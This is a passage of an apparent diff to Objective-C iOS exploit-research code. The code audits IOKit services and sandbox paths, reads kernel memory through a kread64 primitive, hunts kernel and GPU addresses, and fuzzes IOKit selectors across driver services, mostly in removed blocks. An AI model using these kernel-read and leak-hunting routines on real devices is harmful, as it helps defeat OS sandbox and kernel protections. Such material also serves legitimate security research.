+            @"path": p, @"r_ok": @(rOk == 0), @"r_errno": @(rErr),
+            @"w_ok": @(wOk == 0), @"w_errno": @(wErr),
+            @"stat_ok": @(sOk == 0), @"stat_errno": @(sErr),
             @"mode": [NSString stringWithFormat:@"0%o", (unsigned int)stBuf.st_mode]
         }];
     }
@@ -1381,13 +1206,9 @@ static void run_injected_surface_audit_and_report(void) {
     NSString *latestMdPath   = [docDir stringByAppendingPathComponent:@"SurfaceAudit_Latest.md"];
 
     NSMutableDictionary *reportObj = [@{
-        @"timestamp": ts,
-        @"mode": @"read_only_observer_worse_query",
-        @"kbase": @(gKernelBase),
-        @"gpu_va": @(krw_get_agx_va()),
-        @"gpu_span": @(gAgxSpan),
-        @"services": serviceEntries,
-        @"paths": pathEntries
+        @"timestamp": ts, @"mode": @"read_only_observer_worse_query",
+        @"kbase": @(gKernelBase), @"gpu_va": @(krw_get_agx_va()), @"gpu_span": @(gAgxSpan),
+        @"services": serviceEntries, @"paths": pathEntries
     } mutableCopy];
 
     if (recordCount > 0) {
@@ -1395,39 +1216,22 @@ static void run_injected_surface_audit_and_report(void) {
         for (int i = 0; i < recordCount; i++) {
             [gpuCandidates addObject:@{
                 @"tag": records[i].variantName ? [NSString stringWithUTF8String:records[i].variantName] : @"unknown",
-                @"ga": @(records[i].ga),
-                @"span": @(records[i].span),
-                @"gaValid": @(records[i].gaValid)
+                @"ga": @(records[i].ga), @"span": @(records[i].span), @"gaValid": @(records[i].gaValid)
             }];
         }
         reportObj[@"gpuva_candidates"] = gpuCandidates;
     }
 
     NSMutableString *md = [NSMutableString stringWithFormat:
-        @"# Surface & Neighbor Audit Report
+        @"# Surface & Neighbor Audit Report\n\n"
+        "- Timestamp: %@\n"
+        "- GPU VA: `0x%llx` | Span: `0x%llx` | KBase: `0x%llx`\n\n"
+        "## IOKit Services & Neighbors\n\n"
+        "| Service | Present | Status | Prop Keys | Neighbors |\n"
+        "| --- | --- | --- | --- | --- |\n",
+        ts, (unsigned long long)krw_get_agx_va(), (unsigned long long)gAgxSpan, (unsigned long long)gKernelBase];
 
-"
-        "- Timestamp: %@
-"
-        "- GPU VA: `0x%llx` | Span: `0x%llx` | KBase: `0x%llx`
-
-"
-        "## IOKit Services & Neighbors
-
-"
-        "| Service | Present | Status | Prop Keys | Neighbors |
-"
-        "| --- | --- | --- | --- | --- |
-",
-        ts,
-        (unsigned long long)krw_get_agx_va(),
-        (unsigned long long)gAgxSpan,
-        (unsigned long long)gKernelBase];
-
-    NSUInteger confirmedCount = 0;
-    NSUInteger gatedCount = 0;
-    NSUInteger absentCount = 0;
-
+    NSUInteger confirmedCount = 0, gatedCount = 0, absentCount = 0;
     for (NSDictionary *entry in serviceEntries) {
         NSString *st = entry[@"status"] ?: @"";
         if ([st isEqualToString:@"CONFIRMED_OPEN"]) confirmedCount++;
@@ -1436,48 +1240,28 @@ static void run_injected_surface_audit_and_report(void) {
 
         NSArray *nbrs = entry[@"neighbors"] ?: @[];
         NSString *nbrJoined = (nbrs.count > 0) ? [nbrs componentsJoinedByString:@", "] : @"-";
-        [md appendFormat:@"| %@ | %@ | %@ | %@ | %@ |
-",
-         entry[@"service"],
-         [entry[@"present"] boolValue] ? @"yes" : @"no",
-         st,
-         entry[@"prop_keys"],
-         nbrJoined];
+        [md appendFormat:@"| %@ | %@ | %@ | %@ | %@ |\n",
+         entry[@"service"], [entry[@"present"] boolValue] ? @"yes" : @"no", st, entry[@"prop_keys"], nbrJoined];
     }
 
-    [md appendString:@"
-## Sandbox & Environment Paths
-
-| Path | R | W | stat | mode |
-| --- | --- | --- | --- | --- |
-"];
+    [md appendString:@"\n## Sandbox & Environment Paths\n\n| Path | R | W | stat | mode |\n| --- | --- | --- | --- | --- |\n"];
     for (NSDictionary *p in pathEntries) {
-        [md appendFormat:@"| %@ | %d | %d | %d | %@ |
-",
-         p[@"path"],
-         [p[@"r_ok"] boolValue] ? 1 : 0,
-         [p[@"w_ok"] boolValue] ? 1 : 0,
-         [p[@"stat_ok"] boolValue] ? 1 : 0,
-         p[@"mode"]];
+        [md appendFormat:@"| %@ | %d | %d | %d | %@ |\n",
+         p[@"path"], [p[@"r_ok"] boolValue] ? 1 : 0, [p[@"w_ok"] boolValue] ? 1 : 0, [p[@"stat_ok"] boolValue] ? 1 : 0, p[@"mode"]];
     }
 
 #if OBSERVER_FOCUSED_DIFF_ENABLED
     run_focused_selector_and_registry_diff(reportObj, md);
 #endif
-
 #if OBSERVER_INFO_QUERY_AUDIT_ENABLED
     run_info_query_and_masking_audit(reportObj, md);
 #endif
 
-    NSError *jsonErr = nil;
-    NSData *jsonData = [NSJSONSerialization dataWithJSONObject:reportObj
-                                                       options:NSJSONWritingPrettyPrinted
-                                                         error:&jsonErr];
+    NSData *jsonData = [NSJSONSerialization dataWithJSONObject:reportObj options:NSJSONWritingPrettyPrinted error:nil];
     if (jsonData && [jsonData writeToFile:jsonPath atomically:YES]) {
         [jsonData writeToFile:latestJsonPath atomically:YES];
         strlcpy(gLastAuditJsonPath, jsonPath.UTF8String, sizeof(gLastAuditJsonPath));
     }
-
     if ([md writeToFile:mdPath atomically:YES encoding:NSUTF8StringEncoding error:nil]) {
         [md writeToFile:latestMdPath atomically:YES encoding:NSUTF8StringEncoding error:nil];
         strlcpy(gLastAuditMdPath, mdPath.UTF8String, sizeof(gLastAuditMdPath));
@@ -1486,34 +1270,21 @@ static void run_injected_surface_audit_and_report(void) {
     NSMutableArray<NSString *> *confirmedSummaries = [NSMutableArray array];
     for (NSDictionary *entry in serviceEntries) {
         if (![entry[@"status"] isEqualToString:@"CONFIRMED_OPEN"]) continue;
-
         NSMutableArray<NSString *> *okTypes = [NSMutableArray array];
         for (NSDictionary *ot in entry[@"open_types"] ?: @[]) {
-            if (is_zero_kr_string(ot[@"kr"])) {
-                [okTypes addObject:[NSString stringWithFormat:@"t=%@", ot[@"type"]]];
-            }
+            if (is_zero_kr_string(ot[@"kr"])) [okTypes addObject:[NSString stringWithFormat:@"t=%@", ot[@"type"]]];
         }
-
         NSArray *nbrs = entry[@"neighbors"] ?: @[];
         NSString *nbrPreview = (nbrs.count > 0)
             ? [[nbrs subarrayWithRange:NSMakeRange(0, MIN((NSUInteger)3, nbrs.count))] componentsJoinedByString:@"/"]
             : @"-";
-
         [confirmedSummaries addObject:[NSString stringWithFormat:@"%@(%@,%@)",
-                                      entry[@"service"],
-                                      okTypes.count ? [okTypes componentsJoinedByString:@"|"] : @"none",
-                                      nbrPreview]];
+                                      entry[@"service"], okTypes.count ? [okTypes componentsJoinedByString:@"|"] : @"none", nbrPreview]];
     }
 
-    observer_log(@"[SurfaceAudit/Confirmed] %@",
-                 confirmedSummaries.count ? [confirmedSummaries componentsJoinedByString:@"; "] : @"none");
-
+    observer_log(@"[SurfaceAudit/Confirmed] %@", confirmedSummaries.count ? [confirmedSummaries componentsJoinedByString:@"; "] : @"none");
     observer_log(@"[SurfaceAudit] confirmed=%lu gated=%lu absent/other=%lu json=%@ md=%@",
-                 (unsigned long)confirmedCount,
-                 (unsigned long)gatedCount,
-                 (unsigned long)absentCount,
-                 jsonPath,
-                 mdPath);
+                 (unsigned long)confirmedCount, (unsigned long)gatedCount, (unsigned long)absentCount, jsonPath, mdPath);
 
 #if OBSERVER_AUTO_PRESENT_SHARE_SHEET
     krw_share_last_audit_files();
@@ -1527,7 +1298,6 @@ static void audit_candidate_addresses(void) {
         observer_addr_candidate_t item = kCandidateAddrs[i];
         bool validRange = verify_kernel_va_range(item.addr);
         bool policyOk = pp_validate_kernel_address(item.addr);
-
         if (gCustomProvider != NULL && gCustomProvider->kread64 != NULL && policyOk && pp_acquire_execution_lock()) {
             uint64_t word = gCustomProvider->kread64(item.addr);
             pp_release_execution_lock();
@@ -1543,18 +1313,15 @@ static void audit_candidate_addresses(void) {
 }
 
 static NSString *normal_xml(void) {
-    return @"<?xml version="1.0" encoding="UTF-8"?>
-"
-           "<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "
-           ""http://www.apple.com/DTDs/PropertyList-1.0.dtd">
-"
-           "<plist version="1.0"><dict>"
-           "<key>IOSurfaceWidth</key><integer>64</integer>"
-           "<key>IOSurfaceHeight</key><integer>64</integer>"
-           "<key>IOSurfaceBytesPerElement</key><integer>4</integer>"
-           "<key>IOSurfacePixelFormat</key><integer>1111970369</integer>"
-           "</dict></plist>
-";
+    return @"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
+            "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" "
+            "\"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n"
+            "<plist version=\"1.0\"><dict>"
+            "<key>IOSurfaceWidth</key><integer>64</integer>"
+            "<key>IOSurfaceHeight</key><integer>64</integer>"
+            "<key>IOSurfaceBytesPerElement</key><integer>4</integer>"
+            "<key>IOSurfacePixelFormat</key><integer>1111970369</integer>"
+            "</dict></plist>\n";
 }
 
 typedef struct {
@@ -1570,35 +1337,29 @@ static NSString *build_surface_xml_variant(surface_variant_t v, int variantMode)
     if (variantMode == 0) {
         if (v.bytesPerRow > 0) {
             return [NSString stringWithFormat:
-                    @"<?xml version="1.0" encoding="UTF-8"?>
-"
-                    "<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "
-                    ""http://www.apple.com/DTDs/PropertyList-1.0.dtd">
-"
-                    "<plist version="1.0"><dict>"
-                    "<key>IOSurfaceWidth</key><integer>%lld</integer>"
-                    "<key>IOSurfaceHeight</key><integer>%lld</integer>"
-                    "<key>IOSurfaceBytesPerElement</key><integer>%lld</integer>"
-                    "<key>IOSurfacePixelFormat</key><integer>%lld</integer>"
-                    "<key>IOSurfaceBytesPerRow</key><integer>%lld</integer>"
-                    "</dict></plist>
-",
+                    @"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
+                     "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" "
+                     "\"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n"
+                     "<plist version=\"1.0\"><dict>"
+                     "<key>IOSurfaceWidth</key><integer>%lld</integer>"
+                     "<key>IOSurfaceHeight</key><integer>%lld</integer>"
+                     "<key>IOSurfaceBytesPerElement</key><integer>%lld</integer>"
+                     "<key>IOSurfacePixelFormat</key><integer>%lld</integer>"
+                     "<key>IOSurfaceBytesPerRow</key><integer>%lld</integer>"
+                     "</dict></plist>\n",
                     (long long)v.width, (long long)v.height,
                     (long long)v.bpe, (long long)v.pixelFormat, (long long)v.bytesPerRow];
         }
         return [NSString stringWithFormat:
-                @"<?xml version="1.0" encoding="UTF-8"?>
-"
-                "<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "
-                ""http://www.apple.com/DTDs/PropertyList-1.0.dtd">
-"
-                "<plist version="1.0"><dict>"
-                "<key>IOSurfaceWidth</key><integer>%lld</integer>"
-                "<key>IOSurfaceHeight</key><integer>%lld</integer>"
-                "<key>IOSurfaceBytesPerElement</key><integer>%lld</integer>"
-                "<key>IOSurfacePixelFormat</key><integer>%lld</integer>"
-                "</dict></plist>
-",
+                @"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
+                 "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" "
+                 "\"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n"
+                 "<plist version=\"1.0\"><dict>"
+                 "<key>IOSurfaceWidth</key><integer>%lld</integer>"
+                 "<key>IOSurfaceHeight</key><integer>%lld</integer>"
+                 "<key>IOSurfaceBytesPerElement</key><integer>%lld</integer>"
+                 "<key>IOSurfacePixelFormat</key><integer>%lld</integer>"
+                 "</dict></plist>\n",
                 (long long)v.width, (long long)v.height,
                 (long long)v.bpe, (long long)v.pixelFormat];
     }
@@ -1617,35 +1378,29 @@ typedef struct {
 static NSString *build_matrix_surface_xml(surface_matrix_spec_t spec) {
     if (spec.bpr > 0) {
         return [NSString stringWithFormat:
-                @"<?xml version="1.0" encoding="UTF-8"?>
-"
-                "<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "
-                ""http://www.apple.com/DTDs/PropertyList-1.0.dtd">
-"
-                "<plist version="1.0"><dict>"
-                "<key>IOSurfaceWidth</key><integer>%lld</integer>"
-                "<key>IOSurfaceHeight</key><integer>%lld</integer>"
-                "<key>IOSurfaceBytesPerElement</key><integer>%lld</integer>"
-                "<key>IOSurfacePixelFormat</key><integer>%lld</integer>"
-                "<key>IOSurfaceBytesPerRow</key><integer>%lld</integer>"
-                "</dict></plist>
-",
+                @"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
+                 "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" "
+                 "\"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n"
+                 "<plist version=\"1.0\"><dict>"
+                 "<key>IOSurfaceWidth</key><integer>%lld</integer>"
+                 "<key>IOSurfaceHeight</key><integer>%lld</integer>"
+                 "<key>IOSurfaceBytesPerElement</key><integer>%lld</integer>"
+                 "<key>IOSurfacePixelFormat</key><integer>%lld</integer>"
+                 "<key>IOSurfaceBytesPerRow</key><integer>%lld</integer>"
+                 "</dict></plist>\n",
                 (long long)spec.width, (long long)spec.height,
                 (long long)spec.bpe, (long long)spec.pixelFormat, (long long)spec.bpr];
     }
     return [NSString stringWithFormat:
-            @"<?xml version="1.0" encoding="UTF-8"?>
-"
-            "<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "
-            ""http://www.apple.com/DTDs/PropertyList-1.0.dtd">
-"
-            "<plist version="1.0"><dict>"
-            "<key>IOSurfaceWidth</key><integer>%lld</integer>"
-            "<key>IOSurfaceHeight</key><integer>%lld</integer>"
-            "<key>IOSurfaceBytesPerElement</key><integer>%lld</integer>"
-            "<key>IOSurfacePixelFormat</key><integer>%lld</integer>"
-            "</dict></plist>
-",
+            @"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
+             "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" "
+             "\"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n"
+             "<plist version=\"1.0\"><dict>"
+             "<key>IOSurfaceWidth</key><integer>%lld</integer>"
+             "<key>IOSurfaceHeight</key><integer>%lld</integer>"
+             "<key>IOSurfaceBytesPerElement</key><integer>%lld</integer>"
+             "<key>IOSurfacePixelFormat</key><integer>%lld</integer>"
+             "</dict></plist>\n",
             (long long)spec.width, (long long)spec.height,
             (long long)spec.bpe, (long long)spec.pixelFormat];
 }
@@ -1660,8 +1415,7 @@ static uint32_t create_surface(io_connect_t conn, NSString *xml, kern_return_t *
     if (!info) return 0;
     size_t isz = 0xc68;
 
-    kern_return_t kr = IOConnectCallMethod(conn, 0, sc, 1, xc, xlen,
-                                           NULL, NULL, info, &isz);
+    kern_return_t kr = IOConnectCallMethod(conn, 0, sc, 1, xc, xlen, NULL, NULL, info, &isz);
     if (out_kr) *out_kr = kr;
     uint32_t sid = (kr == KERN_SUCCESS && isz >= 0x1c) ? *(uint32_t *)(info + 0x18) : 0;
     free(info);
@@ -1669,13 +1423,7 @@ static uint32_t create_surface(io_connect_t conn, NSString *xml, kern_return_t *
 }
 
 static io_service_t find_agx_service(const char **out_name) {
-    const char *candidates[] = {
-        "AGXAcceleratorG14",
-        "AGXAcceleratorG14P",
-        "AGXAcceleratorG15",
-        "AGXAccelerator",
-        "IOAccelerator"
-    };
+    const char *candidates[] = { "AGXAcceleratorG14", "AGXAcceleratorG14P", "AGXAcceleratorG15", "AGXAccelerator", "IOAccelerator" };
     for (size_t i = 0; i < sizeof(candidates) / sizeof(candidates[0]); i++) {
         io_service_t svc = IOServiceGetMatchingService(0, IOServiceMatching(candidates[i]));
         if (svc != 0) {
@@ -1689,22 +1437,15 @@ static io_service_t find_agx_service(const char **out_name) {
 
 static void log_agx_word_details(uint32_t sid, const uint64_t words[6]) {
     observer_log(@"[AGXWords:sid=%u] w2=0x%llx(%s) w4=0x%llx(%s) w5_span=0x%llx",
-                 sid,
-                 (unsigned long long)words[2], classify_non_kva_word(words[2]),
-                 (unsigned long long)words[4], classify_non_kva_word(words[4]),
-                 (unsigned long long)words[5]);
+                 sid, (unsigned long long)words[2], classify_non_kva_word(words[2]),
+                 (unsigned long long)words[4], classify_non_kva_word(words[4]), (unsigned long long)words[5]);
 }
 
-static uint64_t agx_map_sid(uint32_t sid,
-                            io_connect_t *out_ac,
-                            uint64_t *out_span,
-                            uint64_t *out_kva_cand,
-                            kern_return_t *out_kr) {
+static uint64_t agx_map_sid(uint32_t sid, io_connect_t *out_ac, uint64_t *out_span, uint64_t *out_kva_cand, kern_return_t *out_kr) {
     if (out_ac) *out_ac = 0;
     if (out_span) *out_span = 0;
     if (out_kva_cand) *out_kva_cand = 0;
     if (out_kr) *out_kr = KERN_FAILURE;
-
     memset(gLastWords, 0, sizeof(gLastWords));
 
     const char *svcName = "none";
@@ -1722,9 +1463,7 @@ static uint64_t agx_map_sid(uint32_t sid,
     uint8_t *in = calloc(1, 0x100);
     uint8_t *out_buf = calloc(1, 0x1000);
     if (!in || !out_buf) {
-        free(in);
-        free(out_buf);
-        IOServiceClose(ac);
+        free(in); free(out_buf); IOServiceClose(ac);
         return 0;
     }
 
@@ -1734,14 +1473,9 @@ static uint64_t agx_map_sid(uint32_t sid,
     size_t osz = 0x1000;
     kr = IOConnectCallMethod(ac, 8, NULL, 0, in, 0x100, NULL, NULL, out_buf, &osz);
     uint64_t words[6] = {
-        *(uint64_t *)(out_buf + 0x00),
-        *(uint64_t *)(out_buf + 0x08),
-        *(uint64_t *)(out_buf + 0x10),
-        *(uint64_t *)(out_buf + 0x18),
-        *(uint64_t *)(out_buf + 0x20),
-        *(uint64_t *)(out_buf + 0x28)
+        *(uint64_t *)(out_buf + 0x00), *(uint64_t *)(out_buf + 0x08), *(uint64_t *)(out_buf + 0x10),
+        *(uint64_t *)(out_buf + 0x18), *(uint64_t *)(out_buf + 0x20), *(uint64_t *)(out_buf + 0x28)
     };
-
     for (int i = 0; i < 6; i++) gLastWords[i] = words[i];
 
     observer_log(@"[AGXMap:sid=%u] kr=0x%x osz=0x%zx w=[0x%llx,0x%llx,0x%llx,0x%llx,0x%llx,0x%llx]",
@@ -1750,17 +1484,11 @@ static uint64_t agx_map_sid(uint32_t sid,
 
     for (size_t i = 0; i < 6; i++) {
         uint64_t c = extract_kva_candidate(words[i]);
-        if (c != 0 && out_kva_cand && *out_kva_cand == 0) {
-            *out_kva_cand = c;
-        }
+        if (c != 0 && out_kva_cand && *out_kva_cand == 0) *out_kva_cand = c;
     }
 
-    uint64_t ga = words[0];
-    uint64_t sp = words[5];
-
-    free(in);
-    free(out_buf);
-
+    uint64_t ga = words[0], sp = words[5];
+    free(in); free(out_buf);
     if (out_kr) *out_kr = kr;
     if (out_span) *out_span = sp;
 
@@ -1768,295 +1496,30 @@ static uint64_t agx_map_sid(uint32_t sid,
         IOServiceClose(ac);
         return 0;
     }
-
     if (out_ac) *out_ac = ac;
     return ga;
 }
 
-#if OBSERVER_FULL_SWEEP_ENABLED
-static void probe_every_service_and_param(void) {
-    io_iterator_t iter = 0;
-    kern_return_t ikr = IOServiceGetMatchingServices(0, IOServiceMatching("IOService"), &iter);
-    if (ikr != KERN_SUCCESS || !iter) return;
-
-    uint64_t sweepVals[] = {
-        0ULL, 1ULL, 2ULL, 4ULL, 8ULL, 0x10ULL, 0x100ULL, 0x1000ULL,
-        0x4000ULL, 0x10000ULL, 0x100000ULL, 0x40000000ULL,
-        0x7FFFFFFFULL, 0xFFFFFFFFULL, 0xFFFFFF8000000000ULL, 0xFFFFFFFFFFFFFFFFULL
-    };
-    size_t sweepSizes[] = { 0, 8, 16, 64, 256, 1024 };
-    uint32_t svcCount = 0, openCount = 0, hitCount = 0;
-    const uint32_t maxHitLogs = 120;
-
-    io_service_t svc = 0;
-    while ((svc = IOIteratorNext(iter)) != 0) {
-        svcCount++;
-        io_name_t className = {0};
-        IOObjectGetClass(svc, className);
-
-        for (uint32_t openType = 0; openType <= 8; openType++) {
-            io_connect_t conn = 0;
-            kern_return_t okr = IOServiceOpen(svc, mach_task_self(), openType, &conn);
-            if (okr != KERN_SUCCESS || !conn) continue;
-            openCount++;
-
-            for (uint32_t sel = 0; sel <= 128; sel++) {
-                for (size_t vi = 0; vi < sizeof(sweepVals) / sizeof(sweepVals[0]); vi++) {
-                    uint64_t scIn[4] = {
-                        sweepVals[vi],
-                        (vi + 1 < sizeof(sweepVals) / sizeof(sweepVals[0])) ? sweepVals[vi + 1] : 0ULL,
-                        (vi > 0) ? sweepVals[vi - 1] : 0ULL,
-                        0x1ULL
-                    };
-                    uint64_t scOut[4] = {0};
-                    uint32_t scOutCnt = 4;
-                    uint8_t stOut[256] = {0};
-                    size_t stSz = sizeof(stOut);
-
-                    kern_return_t kr = IOConnectCallMethod(conn, sel, scIn, 4, NULL, 0,
-                                                           scOut, &scOutCnt, stOut, &stSz);
-                    uint64_t w0 = 0, w1 = 0;
-                    memcpy(&w0, stOut + 0x00, sizeof(w0));
-                    memcpy(&w1, stOut + 0x08, sizeof(w1));
-
-                    uint64_t kva = extract_kva_candidate(scOut[0]);
-                    if (!kva) kva = extract_kva_candidate(w0);
-                    if (!kva) kva = extract_kva_candidate(w1);
-
-                    bool nonZero = (scOut[0] != 0 || scOut[1] != 0 || w0 != 0 || w1 != 0);
-                    bool notable = (kr != (kern_return_t)0xe00002c2 &&
-                                    kr != (kern_return_t)0xe00002bc &&
-                                    kr != (kern_return_t)0xe00002c7);
-
-                    if (kva != 0 || ((notable || nonZero) && hitCount < maxHitLogs)) {
-                        hitCount++;
-                        observer_log(@"[FullSweep:%s:t=%u:sel=%u:v=0x%llx] kr=0x%x sc=[0x%llx,0x%llx] w=[0x%llx,0x%llx] kva=0x%llx",
-                                     className, openType, sel, (unsigned long long)sweepVals[vi],
-                                     kr, scOut[0], scOut[1], w0, w1, (unsigned long long)kva);
-                    }
-                }
-
-                for (size_t zi = 0; zi < sizeof(sweepSizes) / sizeof(sweepSizes[0]); zi++) {
-                    size_t sz = sweepSizes[zi];
-                    uint8_t *bufIn = (sz > 0) ? calloc(1, sz) : NULL;
-                    uint64_t scOut[2] = {0};
-                    uint32_t scOutCnt = 2;
-                    uint8_t stOut[256] = {0};
-                    size_t stSz = sizeof(stOut);
-
-                    kern_return_t kr = IOConnectCallMethod(conn, sel, NULL, 0, bufIn, sz,
-                                                           scOut, &scOutCnt, stOut, &stSz);
-                    free(bufIn);
-
-                    uint64_t w0 = 0, w1 = 0;
-                    memcpy(&w0, stOut + 0x00, sizeof(w0));
-                    memcpy(&w1, stOut + 0x08, sizeof(w1));
-
-                    bool nonZero = (scOut[0] != 0 || w0 != 0 || w1 != 0);
-                    bool notable = (kr != (kern_return_t)0xe00002c2 &&
-                                    kr != (kern_return_t)0xe00002bc &&
-                                    kr != (kern_return_t)0xe00002c7);
-
-                    if ((notable || nonZero) && hitCount < maxHitLogs) {
-                        hitCount++;
-                        observer_log(@"[FullSweep:%s:t=%u:sel=%u:sz=%zu] kr=0x%x sc0=0x%llx w=[0x%llx,0x%llx]",
-                                     className, openType, sel, sz, kr, scOut[0], w0, w1);
-                    }
-                }
-            }
-            IOServiceClose(conn);
-        }
-        IOObjectRelease(svc);
-    }
-    IOObjectRelease(iter);
-    observer_log(@"[FullSweep] bitti: svcs=%u opens=%u hits=%u", svcCount, openCount, hitCount);
-}
-#endif
-
-#if OBSERVER_EXHAUSTIVE_SCAN_ENABLED
-static void probe_all_services_exhaustive(void) {
-    const char *svcList[] = {
-        "IOSurfaceRoot", "IOMobileFramebuffer", "AppleJPEGDriver", "AppleAVE2Driver",
-        "AppleH13CamIn", "AppleSPU", "AppleSEPManager", "IOHIDSystem",
-        "AGXAcceleratorG14", "AGXAcceleratorG14P", "AGXAccelerator", "IOAccelerator"
-    };
-    uint64_t scalarSweep[] = {
-        0ULL, 1ULL, 2ULL, 4ULL, 8ULL, 0x10ULL, 0x1000ULL, 0x10000ULL,
-        0x40000000ULL, 0xFFFFFFFFULL, 0xFFFFFF8000000000ULL, 0xFFFFFFFFFFFFFFFFULL
-    };
-    uint32_t loggedHits = 0;
-    const uint32_t maxLoggedHits = 60;
-
-    for (size_t i = 0; i < sizeof(svcList) / sizeof(svcList[0]); i++) {
-        io_service_t svc = IOServiceGetMatchingService(0, IOServiceMatching(svcList[i]));
-        if (!svc) continue;
-        for (uint32_t openType = 0; openType <= 4; openType++) {
-            io_connect_t conn = 0;
-            if (IOServiceOpen(svc, mach_task_self(), openType, &conn) != KERN_SUCCESS || !conn) continue;
-
-            for (uint32_t sel = 0; sel <= 64; sel++) {
-                for (size_t si = 0; si < sizeof(scalarSweep) / sizeof(scalarSweep[0]); si++) {
-                    uint64_t scIn[2] = { scalarSweep[si], 0ULL };
-                    uint64_t scOut[4] = {0};
-                    uint32_t scOutCnt = 4;
-                    uint8_t stOut[128] = {0};
-                    size_t stSz = sizeof(stOut);
-
-                    kern_return_t kr = IOConnectCallMethod(conn, sel, scIn, 2, NULL, 0,
-                                                           scOut, &scOutCnt, stOut, &stSz);
-                    uint64_t w0 = 0;
-                    memcpy(&w0, stOut + 0, sizeof(w0));
-                    bool nonZero = (scOut[0] != 0 || scOut[1] != 0 || w0 != 0);
-                    bool notableKr = (kr != (kern_return_t)0xe00002c2 &&
-                                      kr != (kern_return_t)0xe00002bc &&
-                                      kr != (kern_return_t)0xe00002c7);
-
-                    if ((notableKr || nonZero) && loggedHits < maxLoggedHits) {
-                        loggedHits++;
-                        observer_log(@"[AllProbe:%s:t=%u:sel=%u] kr=0x%x sc0=0x%llx w0=0x%llx",
-                                     svcList[i], openType, sel, kr, scOut[0], w0);
-                    }
-                }
-            }
-            IOServiceClose(conn);
-        }
-        IOObjectRelease(svc);
-    }
-}
-#endif
-
-#if OBSERVER_DEEP_PROBE_ENABLED
-static void probe_agx_type1_selectors_and_cmds(uint32_t sampleSid) {
-    const char *svcName = "none";
-    io_service_t agx = find_agx_service(&svcName);
-    if (!agx) return;
-
-    io_connect_t ac = 0;
-    kern_return_t okr = IOServiceOpen(agx, mach_task_self(), 1, &ac);
-    IOObjectRelease(agx);
-    if (okr != KERN_SUCCESS || !ac) return;
-
-    uint32_t cmdCodes[] = { 0x82U, 0x00U, 0x01U, 0x02U, 0x80U, 0x81U, 0x83U, 0x84U };
-    uint32_t notableCount = 0;
-
-    for (uint32_t sel = 0; sel <= 32; sel++) {
-        for (size_t ci = 0; ci < sizeof(cmdCodes) / sizeof(cmdCodes[0]); ci++) {
-            uint8_t in[0x100] = {0};
-            uint8_t outBuf[0x200] = {0};
-            size_t osz = sizeof(outBuf);
-
-            *(uint32_t *)(in + 0x00) = cmdCodes[ci];
-            *(uint32_t *)(in + 0x38) = sampleSid;
-
-            kern_return_t kr = IOConnectCallMethod(ac, sel, NULL, 0, in, sizeof(in),
-                                                   NULL, NULL, outBuf, &osz);
-            uint64_t o0 = 0, o1 = 0, o2 = 0, o3 = 0;
-            memcpy(&o0, outBuf + 0x00, sizeof(o0));
-            memcpy(&o1, outBuf + 0x08, sizeof(o1));
-            memcpy(&o2, outBuf + 0x10, sizeof(o2));
-            memcpy(&o3, outBuf + 0x18, sizeof(o3));
-
-            bool nonZeroOut = (o0 != 0 || o1 != 0 || o2 != 0 || o3 != 0);
-            bool unusualKr = (kr != (kern_return_t)0xe00002c2 &&
-                              kr != (kern_return_t)0xe00002bc &&
-                              kr != (kern_return_t)0xe00002c7);
-
-            if (unusualKr || nonZeroOut) {
-                notableCount++;
-                if (notableCount <= 24) {
-                    observer_log(@"[AGXProbe:%s:sel=%u:cmd=0x%x] kr=0x%x osz=0x%zx o=[0x%llx,0x%llx,0x%llx,0x%llx]",
-                                 svcName, sel, cmdCodes[ci], kr, osz, o0, o1, o2, o3);
-                }
-            }
-        }
-    }
-
-    observer_log(@"[AGXProbe:%s] type=1 tarama bitti (notable=%u).", svcName, notableCount);
-    IOServiceClose(ac);
-}
-
-static void probe_jpeg_registry_and_extra_structs(void) {
-    io_service_t s = IOServiceGetMatchingService(0, IOServiceMatching("AppleJPEGDriver"));
-    if (!s) return;
-
-    CFMutableDictionaryRef props = NULL;
-    if (IORegistryEntryCreateCFProperties(s, &props, kCFAllocatorDefault, 0) == KERN_SUCCESS && props) {
-        observer_log(@"[JPEGDeep:Reg] keys=%ld", (long)CFDictionaryGetCount(props));
-        CFRelease(props);
-    }
-
-    io_connect_t conn = 0;
-    if (IOServiceOpen(s, mach_task_self(), 0, &conn) != KERN_SUCCESS || !conn) {
-        IOObjectRelease(s);
-        return;
-    }
-    IOObjectRelease(s);
-
-    size_t extraSizes[] = { 16, 32, 128, 512 };
-    uint32_t targetSels[] = { 0, 1, 2, 3, 4, 8, 16 };
-
-    for (size_t si = 0; si < sizeof(targetSels) / sizeof(targetSels[0]); si++) {
-        uint32_t sel = targetSels[si];
-        for (size_t zi = 0; zi < sizeof(extraSizes) / sizeof(extraSizes[0]); zi++) {
-            size_t inSz = extraSizes[zi];
-            uint8_t *stIn = calloc(1, inSz);
-            if (!stIn) continue;
-            *(uint32_t *)(stIn + 0) = (uint32_t)inSz;
-
-            uint64_t scOut[4] = {0};
-            uint32_t scCnt = 4;
-            uint8_t stOut[256] = {0};
-            size_t stSz = sizeof(stOut);
-
-            kern_return_t kr = IOConnectCallMethod(conn, sel, NULL, 0, stIn, inSz,
-                                                   scOut, &scCnt, stOut, &stSz);
-            uint64_t w0 = 0;
-            memcpy(&w0, stOut + 0, sizeof(w0));
-            if (kr != (kern_return_t)0xe00002c2 || scOut[0] != 0 || w0 != 0) {
